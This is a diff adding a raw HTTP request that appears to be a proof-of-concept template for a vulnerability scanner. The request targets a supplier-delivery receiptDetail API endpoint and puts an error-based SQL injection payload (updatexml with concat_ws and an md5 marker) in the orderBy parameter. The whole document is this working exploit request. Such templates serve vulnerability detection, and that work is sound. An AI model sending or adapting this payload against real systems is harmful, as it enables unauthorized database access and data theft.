@@ -1,0 +1,9 @@
+GET /adpweb/api/srm/delivery/receiptDetail?orderBy=updatexml(1,concat_ws(0x7e,md5(10086)),1)&pageSize=1&pageNumber=1 HTTP/1.1
+Host: 
+Accept: application/x-shockwave-flash, image/gif, image/x-xbitmap, image/jpeg, image/pjpeg, application/vnd.ms-excel, application/vnd.ms-powerpoint, application/msword, */*
+Accept-Encoding: identity
+Accept-Language: zh-cn,zh;q=0.8,en-us;q=0.5,en;q=0.3
+Connection: keep-alive
+Dnt: 1
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
